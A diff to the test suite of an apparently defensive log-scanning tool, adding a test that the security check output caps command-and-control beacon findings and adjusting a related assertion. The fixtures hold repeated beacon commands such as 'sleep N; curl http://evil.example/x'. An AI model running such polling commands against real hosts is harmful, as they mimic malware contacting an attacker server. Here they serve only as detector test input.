@@ -205,6 +205,16 @@ def test_thousands_of_commands_stay_bounded_and_a_worse_one_is_kept():
     assert len(found) == 2 * MAX_COMMAND_FINDINGS
 
 
+def test_many_beacons_leave_room_for_other_findings_in_check(tmp_path):
+    # `check` prints 10 findings, worst first.
+    beacons = [f"sleep {i}; curl http://evil.example/x" for i in range(1, 13)]
+    log = _log(tmp_path, LAN, *beacons, *["pytest tests/a.py"] * 12)
+    text = CliRunner().invoke(cli, ["check", "--security", "--log", str(log)]).output
+    listed = text.split("warning(s):")[1].split("SECURITY ALERTS")[0]
+    assert listed.count("[c2_beacon]") == MAX_COMMAND_FINDINGS + 1  # and the LAN poll
+    assert "[loop]" in listed
+
+
 def test_no_note_when_every_command_is_listed():
     found = _beacons(_scan(*[f"sleep {i}; curl http://evil.example/x"
                              for i in range(MAX_COMMAND_FINDINGS)]))
@@ -224,7 +234,7 @@ def test_variants_of_a_poll_do_not_lower_the_score(template, extra, score, code)
     overall = set()
     for n in (1, 3, 10):
         found = _scan(*[template.format(i) for i in range(1, n + 1)]) + [high] * extra
-        assert len(_beacons(found)) == n
+        assert len(_beacons(found)) == min(n, MAX_COMMAND_FINDINGS)
         assert calculate_security_score(found) == score
         assert _security_exit_code(score) == code
         overall.add(calculate_health(found, include_security=True).overall_score)
